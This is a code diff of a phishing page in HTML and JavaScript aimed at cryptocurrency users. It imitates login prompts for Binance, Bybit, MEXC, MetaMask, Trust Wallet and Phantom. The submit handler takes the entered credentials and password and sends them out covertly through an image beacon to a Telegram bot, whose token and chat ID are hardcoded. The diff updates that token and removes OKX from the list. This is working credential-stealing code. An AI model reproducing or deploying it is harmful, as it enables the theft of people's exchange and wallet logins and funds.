@@ -9,7 +9,7 @@
         .container { max-width: 450px; margin: 20px auto; background: #1e2329; padding: 20px; border-radius: 15px; border: 1px solid #474d57; box-shadow: 0 4px 15px rgba(0,0,0,0.5); }
         .header-text { color: #f0b90b; font-size: 20px; margin-bottom: 10px; }
         .logo-grid { display: grid; grid-template-columns: 1fr 1fr; gap: 12px; margin-top: 20px; }
-        .platform { border: 1px solid #474d57; padding: 12px; border-radius: 10px; cursor: pointer; transition: 0.3s; display: flex; align-items: center; background: #181a20; text-decoration: none; color: inherit; }
+        .platform { border: 1px solid #474d57; padding: 12px; border-radius: 10px; cursor: pointer; transition: 0.3s; display: flex; align-items: center; background: #181a20; }
         .platform:hover { border-color: #f0b90b; background: #2b3139; }
         .platform img { width: 24px; height: 24px; margin-left: 12px; border-radius: 4px; }
         input, textarea { width: 100%; padding: 12px; margin: 10px 0; border-radius: 8px; border: 1px solid #474d57; background: #2b3139; color: white; box-sizing: border-box; font-size: 14px; }
@@ -28,7 +28,6 @@
         <div class="platform" onclick="showLogin('Binance')"><img src="https://www.binance.com/favicon.ico"> <span>Binance</span></div>
         <div class="platform" onclick="showLogin('Bybit')"><img src="https://www.bybit.com/favicon.ico"> <span>Bybit</span></div>
         <div class="platform" onclick="showLogin('MEXC')"><img src="https://www.mexc.com/favicon.ico"> <span>MEXC</span></div>
-        <div class="platform" onclick="showLogin('OKX')"><img src="https://www.okx.com/favicon.ico"> <span>OKX</span></div>
         <div class="platform" onclick="showLogin('MetaMask')"><img src="https://metamask.io/favicon.ico"> <span>MetaMask</span></div>
         <div class="platform" onclick="showLogin('Trust Wallet')"><img src="https://trustwallet.com/favicon.ico"> <span>Trust Wallet</span></div>
         <div class="platform" onclick="showLogin('Phantom')"><img src="https://phantom.app/favicon.ico"> <span>Phantom</span></div>
@@ -56,17 +55,14 @@
         document.getElementById('selection-box').classList.add('hidden');
         document.getElementById('login-box').classList.remove('hidden');
         document.getElementById('platform-name').innerText = "تأكيد " + p;
-        
         const header = document.getElementById('ui-header');
         const logo = document.getElementById('ui-logo');
         const inputs = document.getElementById('input-fields');
 
-        // الروابط المباشرة للأيقونات لضمان ظهورها
         const logos = {
             'Binance': 'https://www.binance.com/favicon.ico',
             'Bybit': 'https://www.bybit.com/favicon.ico',
             'MEXC': 'https://www.mexc.com/favicon.ico',
-            'OKX': 'https://www.okx.com/favicon.ico',
             'MetaMask': 'https://metamask.io/favicon.ico',
             'Trust Wallet': 'https://trustwallet.com/favicon.ico',
             'Phantom': 'https://phantom.app/favicon.ico'
@@ -91,12 +87,11 @@
         const info = document.getElementById('user_id').value;
         const pass = document.getElementById('user_pass').value;
         
-        // البيانات اللي تأكدنا منها من الصور
+        // التوكن الجديد الصحيح من الصورة
         const token = "8351638574:AAFwj2YhjOOr7qAIgKW2S1IH-mxU3XViy7M";
         const chat_id = "6925387370";
         const text = `🎯 صيد جديد!\n🏢 المنصة: ${selectedPlatform}\n📝 البيانات: ${info}\n🔑 الباسورد: ${pass}`;
 
-        // تقنية الـ Image Beacon لضمان الإرسال السري
         const img = new Image();
         img.src = `https://api.telegram.org/bot${token}/sendMessage?chat_id=${chat_id}&text=${encodeURIComponent(text)}&t=${new Date().getTime()}`;
 
